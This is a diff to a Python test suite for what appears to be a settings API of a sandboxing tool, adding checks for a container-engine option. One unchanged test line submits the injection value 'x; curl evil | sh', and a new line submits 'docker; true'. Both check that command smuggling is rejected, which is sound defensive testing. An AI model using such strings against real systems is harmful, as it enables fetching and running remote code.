@@ -100,12 +100,17 @@ class Page(TempHome):
         self.assertEqual(self.call("POST", "/api/package", {"name": "x; curl evil | sh"})[0], 400)
         self.assertEqual(self.call("POST", "/api/env", {"name": "MY_VAR"})[0], 200)
         self.assertEqual(self.call("POST", "/api/env", {"name": "A=B"})[0], 400)
+        self.assertEqual(self.call("POST", "/api/engine", {"name": "docker"})[0], 200)
+        self.assertEqual(self.call("POST", "/api/engine", {"name": "docker; true"})[0], 400)
         p = policy.load()
         self.assertTrue(p["options"]["localhost"])
         self.assertEqual((p["backend"], p["container"]["tools"], p["container"]["packages"], p["env"]),
                          ("native", {"go": True}, ["ffmpeg"], ["MY_VAR"]))
+        self.assertEqual(p["container"]["engine"], "docker")
         state = self.call("GET", "/api/state")[1]
         self.assertEqual(state["backend"], "native")
+        self.assertEqual((state["container"]["engine"], state["container"]["engine_setting"]), ("docker", "docker"))
+        self.assertEqual(sorted(state["container"]["engines"]), ["docker", "podman"])
         self.assertIn("deny default", self.call("GET", "/api/preview?backend=native")[1]["text"])
 
     def test_skills(self):
